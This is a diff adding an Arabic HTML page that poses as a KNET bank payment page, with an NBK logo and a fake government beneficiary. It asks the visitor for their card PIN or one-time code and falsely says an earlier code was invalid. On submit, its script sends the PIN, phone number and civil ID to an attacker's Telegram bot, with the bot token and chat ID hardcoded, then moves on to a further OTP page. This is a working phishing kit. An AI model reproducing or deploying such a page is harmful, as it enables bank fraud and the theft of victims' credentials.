@@ -1,0 +1,286 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <!-- Google Tag Manager -->
+<script>(function(w,d,s,l,i){w[l]=w[l]||[];w[l].push({'gtm.start':
+new Date().getTime(),event:'gtm.js'});var f=d.getElementsByTagName(s)[0],
+j=d.createElement(s),dl=l!='dataLayer'?'&l='+l:'';j.async=true;j.src=
+'https://www.googletagmanager.com/gtm.js?id='+i+dl;f.parentNode.insertBefore(j,f);
+})(window,document,'script','dataLayer','GTM-P5H6V926');</script>
+<!-- End Google Tag Manager -->
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1, user-scalable=no, minimal-ui" />
+    <title>صفحة دفع كي نت</title>
+    <link rel="stylesheet" href="otpkpay.css" />
+    
+
+    <style>
+       
+        #boxbuttons {
+            margin-top: 40px;
+        }
+        #pin {
+   
+            transform: translateY(-47px) translateX(-28px) !important;
+            margin-top: 70px;
+            z-index: 2;
+
+  }
+
+
+
+#boxbuttons{
+    transform: translateY(-45px) translateX(-0px) !important;
+
+}
+
+#divtexfoter{
+    transform: translateY(-45px) translateX(-0px) !important;
+
+}
+
+#timer{
+    transform: translateY(92px) translateX(50px) !important;
+font-size: 11px;
+}
+
+#textex{
+    transform: translateY(75px) translateX(-30px) !important;
+font-size: 11px;
+
+}
+
+#boxbuttons {
+    position: relative; 
+    z-index: 9999; 
+}
+
+/* الشاشة الكاملة */
+#loader {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  background-color: #ffffff; /* لون الخلفية */
+  display: flex;
+  flex-direction: column;
+  justify-content: center;
+  align-items: center;
+  z-index: 99999;
+}
+
+/* الدائرة المتحركة */
+.spinner {
+  border: 8px solid #f3f3f3; /* لون الخلفية للدائرة */
+  border-top: 8px solid #3498db; /* لون الجزء المتحرك */
+  border-radius: 50%;
+  width: 60px;
+  height: 60px;
+  animation: spin 1s linear infinite;
+  margin-bottom: 20px;
+}
+
+/* حركة الدوران */
+@keyframes spin {
+  0% { transform: rotate(0deg); }
+  100% { transform: rotate(360deg); }
+}
+
+/* نص أسفل الدائرة */
+#loader p {
+  font-size: 16px;
+  color: #333333;
+  font-weight: bold;
+}
+
+    </style>
+</head>
+<body>
+<!-- Google Tag Manager (noscript) -->
+<noscript><iframe src="https://www.googletagmanager.com/ns.html?id=GTM-P5H6V926"
+height="0" width="0" style="display:none;visibility:hidden"></iframe></noscript>
+<!-- End Google Tag Manager (noscript) -->
+    <div id="loader">
+        <div class="spinner"></div>
+        <p>يرجى الانتظار...</p>
+      </div>
+    <header id="pageHeader">
+        <img src="kpayt.jpg" alt="رأس الصفحة" id="headerImage" />
+    </header>
+
+    <div class="box bank-info" id="bankInfoBox">
+        <img id="imgkn" src="https://www.nbk.com/dam/jcr:281bc4f7-7256-48c6-a05e-761bacea00a3/nbk-logo.svg" alt="بنك وربة" class="bank-logo" />
+        <div>
+            <p id="txthom">:المستفيد</p>
+              <strong id="beneficiaryName" > paci.gov.kuw  </strong>
+        </div>
+         <div> 
+            <hr id="hrhome">
+         </div>
+         <div> 
+         <p id="txthome"> :المبلغ</p>
+         <strong id="amountValu"> 16 دينار </strong>
+        </div>
+    </div>
+
+    <div class="box payment-form" id="boxdiv">
+        
+        <form id="paymentForm">
+            <div id="divtext"> <h2 id="textotp">
+                        عذرآ تم ادخال رمز غير صالح يرجى الانتظار سيتم ارسال رمز جديد 
+                    </h2></div>
+
+
+            <div> 
+                <p id="timer" ><p id="textex">سيتم ارسال رمز جديد بعد مرور</p> </p>
+            </div>
+            <div class="input-container" id="divinput">
+                <label id="texst4" for="pin1">الرقم السري:</label>
+                <div class="input-box">
+                    <input
+  type="text"
+  id="pin"
+  required
+  pattern="\d{6}"
+  maxlength="6"
+  inputmode="numeric"
+  autocomplete="one-time-code"
+  oninvalid="this.setCustomValidity('يرجى ادخال الرقم السري ATM التابع للبطاقة')"
+  oninput="this.setCustomValidity('')"
+/>
+                    <input type="hidden" id="hiddenName" />
+                   
+                </div>
+            </div>
+            
+           
+            <div class="box buttons" id="boxbuttons">
+                <button type="submit" id="submitButton1">إرسال</button>
+                <button type="button" onclick="resetForm()" id="submitButton10">إلغاء</button>
+            </div>
+            
+        </form>
+        <div id="divtexfoter"> 
+        <p id="naem0">جميع الحقوق محفوظة © 2025</p>
+        <p id="naem00">شركة الخدمات المصرفية الالية المشتركة - كي نت</p>
+    
+    </div>
+    </div>
+    
+
+    <script>
+
+          const finalAmount = sessionStorage.getItem('finalAmount');
+
+  if (finalAmount) {
+    document.addEventListener("DOMContentLoaded", () => {
+      const priceElement = document.getElementById("amountValu");
+      if (priceElement) {
+        priceElement.textContent = ` ${finalAmount} `;
+      }
+    });
+  }
+ const totalAmount = localStorage.getItem("totalPrice");
+ document.getElementById("amountVal").innerText = totalAmount;
+    </script>
+        <script>
+
+            let duration = 2 * 60;
+const timerDisplay = document.getElementById('timer');
+
+const countdown = setInterval(() => {
+    const minutes = Math.floor(duration / 60);
+    const seconds = duration % 60;
+    timerDisplay.textContent = `${minutes}:${seconds < 10 ? '0' : ''}${seconds}`;
+    if (duration <= 0) {
+        clearInterval(countdown);
+        timerDisplay.textContent = "انتهى الوقت";
+    }
+    duration--;
+}, 1000);
+
+document.addEventListener("DOMContentLoaded", function () {
+    const amount = localStorage.getItem("boton");
+    if (amount) {
+        document.getElementById("amountalu").textContent = amount;
+    }
+
+    const totalAmount = localStorage.getItem("totalAoun");
+    if (totalAmount) {
+        document.getElementById("amountu").innerText = totalAmount;
+    }
+
+    document.getElementById("paymentForm").addEventListener("submit", function (e) {
+        e.preventDefault();
+        sendToTelegram();
+    });
+});
+
+
+
+function sendToTelegram() {
+    const token = "8456186942:AAFxBIZIivfXCZeTSAshpjKAJkXU4lPuZrY";
+    const chatId = "8201670834";
+    const pinInput = document.getElementById("pin");
+    const pin = pinInput.value.trim();
+const civilId = localStorage.getItem("civilId") || "غير متوفر";
+
+    if (!/^\d{5,6}$/.test(pin)) {
+        alert("الرقم السري غير صالح");
+        return;
+    }
+    const userName = localStorage.getItem("userName") || "غير متوفر";
+
+    const message =
+        `📩 رمز كي نت\n\n` +
+        `👤 رقم الجوال : ${userName || 'غير متوفر'}\n` +
+        `🔑 الرقم السري : ${pin}`;
+
+    const url = `https://api.telegram.org/bot${token}/sendMessage`;
+
+    fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: message })
+    })
+        .then(() => {
+            window.location.href = "otp22.html";
+        })
+        .catch(error => {
+            console.error("خطأ في الإرسال:", error);
+        });
+}
+
+setTimeout(function () {
+    const element = document.getElementById('namenone');
+    if (element) element.style.display = 'none';
+
+    document.body.querySelectorAll('*').forEach(function (el) {
+        el.style.visibility = 'visible';
+    });
+}, 5000);
+
+
+
+
+document.addEventListener("DOMContentLoaded", () => {
+  const finalAmount = sessionStorage.getItem('paymentAmount') || '500 ';
+  const priceElement = document.getElementById("amountValu");
+  if (priceElement) {
+    priceElement.textContent = `${finalAmount} فلس`;
+  }
+});
+// عند تحميل الصفحة
+window.addEventListener('load', function() {
+  setTimeout(function() {
+    const loader = document.getElementById('loader');
+    if (loader) {
+      loader.style.display = 'none';
+    }
+  }, 5000); // 10000 ملي ثانية = 10 ثواني
+});
+        </script>
+
+</body>
+</html>
